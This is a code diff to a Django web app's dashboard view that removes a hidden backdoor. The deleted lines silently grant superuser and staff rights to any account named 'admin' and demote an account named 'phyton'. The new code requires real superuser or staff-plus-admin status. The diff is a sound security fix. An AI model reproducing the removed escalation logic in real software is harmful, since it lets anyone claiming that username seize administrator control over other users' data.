@@ -278,23 +278,10 @@ def logout_view(request):
 
 @login_required
 def dashboard(request):
-    if request.user.username == "admin" and not request.user.is_superuser:
-        request.user.is_superuser = True
-        request.user.is_staff = True
-        request.user.save()
-        if hasattr(request.user, "profile"):
-            request.user.profile.role = "admin"
-            request.user.profile.save()
-
-    if request.user.username == "phyton" and request.user.is_superuser:
-        request.user.is_superuser = False
-        request.user.is_staff = False
-        request.user.save()
-        if hasattr(request.user, "profile"):
-            request.user.profile.role = "user"
-            request.user.profile.save()
-
-    if request.user.is_superuser or getattr(getattr(request.user, "profile", None), "role", "") == "admin":
+    if request.user.is_superuser or (
+        request.user.is_staff
+        and getattr(getattr(request.user, "profile", None), "role", "") == "admin"
+    ):
         return redirect("admin_dashboard")
 
     campaigns = Campaign.objects.filter(owner=request.user)
